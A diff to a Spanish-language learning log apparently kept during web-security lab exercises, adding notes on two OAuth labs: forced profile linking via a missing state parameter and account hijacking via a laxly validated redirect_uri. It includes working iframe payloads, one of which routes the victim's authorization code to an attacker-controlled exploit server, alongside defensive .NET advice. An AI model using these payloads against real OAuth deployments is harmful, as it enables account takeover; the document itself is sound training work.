@@ -1,8 +1,8 @@
 # Bitácora de Aprendizaje — DevSecOps Lab
 
-## 📍 Estado actual (actualizado: 2026-11-18)
+## 📍 Estado actual (actualizado: 2026-11-21)
 - **Módulo en curso:** OAuth 2.0 ▶️ → siguiente: **XSS**
-- **Último lab:** Authentication bypass via OAuth implicit flow (18-11)
+- **Último lab:** OAuth account hijacking via redirect_uri (21-11)
 - **Progreso Fase 1:** SQLi ✅ · Access Control ✅ · Authentication ✅ · JWT ✅ · OAuth ▶️ · XSS · CSRF · SSRF · XXE
 
 ## 🗂️ Índice
@@ -1210,3 +1210,45 @@ Completados los labs de SQLi que la plataforma no tenía marcados (WHERE/hidden 
   - NUNCA fiarse de email/username enviados por el cliente en el paso de login. Derivar la identidad del
     **access token validado** (userinfo del proveedor con el token, o validar el id_token).
   - No usar implicit flow → authorization code + PKCE.
+
+### 2026-11-21 (sábado) — OAuth 2.0
+
+### Lab: Forced OAuth profile linking ✅ (Practitioner)
+- **El bug:** la función de "vincular perfil social" NO lleva parámetro **`state`** → es CSRF-able. Fuerzo
+  a la víctima a vincular MI cuenta social a SU cuenta de la app; luego entro con mi social y caigo en su cuenta.
+- **El ataque:**
+  1. Capturo un `GET /oauth-linking?code=<MI_CODE>` fresco y lo **DROP** (el code es de un solo uso).
+  2. Exploit server: `<iframe src="https://LAB/oauth-linking?code=MI_CODE"></iframe>`.
+  3. **Deliver to victim** (NO View) → el navegador del admin, logueado, completa la vinculación con mi code
+     → mi social queda pegada a la cuenta del admin.
+  4. Logout → "Log in with social" → entro como admin → resuelto.
+- **Dos errores por no leer (fichados):**
+  1. El propio lab te da las cuentas sociales; no me di cuenta y las busqué por otro lado.
+  2. Faltaba **DROPear** la petición del code → sin eso el code se gasta y el exploit no vincula nada.
+- **Patrón madre (CSRF):** falta el `state` → el flujo no verifica que la vinculación la inició el propio
+  usuario. El "quién" de la vinculación = quién carga el iframe (por eso Deliver to victim, no View).
+- **Defensa (.NET):** parámetro `state` (token CSRF ligado a la sesión) en TODO flujo OAuth, validado al
+  volver; el endpoint de vinculación debe exigirlo.
+
+### Lab: OAuth account hijacking via redirect_uri ✅ (Practitioner)
+- **El bug:** el OAuth server NO valida estrictamente el `redirect_uri` → acepto cambiarlo a MI dominio.
+  Así desvío el **código de autorización de la víctima a mi exploit server**, lo leo de mis logs y lo uso
+  yo para entrar en su cuenta.
+- **El ataque:**
+  1. Exploit server: `<iframe src="https://OAUTH/auth?client_id=...&redirect_uri=https://MI-EXPLOIT&response_type=code&scope=openid%20profile%20email">`.
+  2. **Deliver to victim** → el navegador del admin pide el /auth con mi redirect_uri → el OAuth server lo
+     redirige a MI exploit server con `?code=<CODE_DEL_ADMIN>`.
+  3. Leo el code en el **Access log** del exploit server.
+  4. Replico ese code en el callback REAL: `https://APP/oauth-callback?code=<CODE_DEL_ADMIN>` → la app
+     intercambia el code, obtiene el perfil del admin, me crea sesión de admin → resuelto.
+- **Código ganador:** `De7wcmEYcJX_LBfYMAvf8JhQsbVeNRS1uLQg9b4tGMJ`.
+- **El error (diferencia con el lab anterior):** pensé que era como el Forced linking (deliver → login
+  automático), pero aquí el exploit solo HARVESTEA el code; el login final lo hago yo replicando el code.
+  Además los logs tenían varios codes viejos de pruebas → el que funcionó fue el ÚLTIMO, fresco. Code de un
+  solo uso: usar siempre el recién generado (estado muerto ≠ fallo del método).
+- **Honestidad:** revisé la solución para ver cómo se MONTA el iframe (junior; sabía que iba por iframe pero
+  no la sintaxis). El razonamiento —redirect_uri laxo → robar code → replicar— era mío.
+- **Patrón madre:** el server confía en un `redirect_uri` que controla el atacante → entrega el código a
+  donde diga el atacante.
+- **Defensa (.NET):** **allowlist estricta de redirect_uri** (comparación exacta, no "empieza por"); el
+  OAuth server solo redirige a URIs pre-registradas. Nunca aceptar un redirect_uri arbitrario del request.
